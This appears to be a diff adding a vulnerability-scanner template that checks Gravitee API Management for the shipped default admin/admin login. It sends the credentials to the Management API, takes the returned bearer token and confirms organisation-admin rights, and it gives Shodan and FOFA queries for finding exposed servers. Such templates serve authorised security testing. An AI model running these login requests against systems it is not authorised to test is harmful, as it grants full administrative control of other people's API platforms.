@@ -1,0 +1,70 @@
+id: gravitee-apim-default-login
+
+info:
+  name: Gravitee APIM - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Gravitee API Management contains a default login caused by the shipped gravitee.yml defining an in-memory admin user with the password admin and the ORGANIZATION:ADMIN role, letting remote attackers sign in to the Management API and control every API, plan, application and user.
+  reference:
+    - https://github.com/gravitee-io/gravitee-api-management/blob/4.13.6/gravitee-apim-distribution/gravitee-apim-distribution-standalone/gravitee-apim-distribution-standalone-rest-api/src/main/resources/config/gravitee.yml
+    - https://documentation.gravitee.io/apim/getting-started/local-install-with-docker
+    - https://hub.docker.com/r/graviteeio/apim-management-api
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: gravitee
+    product: api_management
+    shodan-query: http.html:"gravitee-logo-cyan.svg"
+    fofa-query: body="gravitee-logo-cyan.svg"
+  tags: gravitee,apim,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /management/organizations/DEFAULT/user/login HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Basic {{base64(username + ':' + password)}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "BEARER", "token")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+        internal: true
+
+    extractors:
+      - type: json
+        name: token
+        part: body
+        json:
+          - '.token'
+        internal: true
+
+  - raw:
+      - |
+        GET /management/organizations/DEFAULT/user HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer {{token}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"sourceId\"\\s*:\\s*\"admin\"", body)'
+          - 'contains_all(body, "ORGANIZATION:ADMIN", "organizationId")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4b0a00483046022100a1f52d89ec0f22f17665b384580650694bf8876bc62a1226b176e5ea230695f6022100e4158190efb7f5e7515cae506d4a0d30308524e9b058e61be71e3345ba7e1ada:922c64590222798bb761d5b6d8e72950
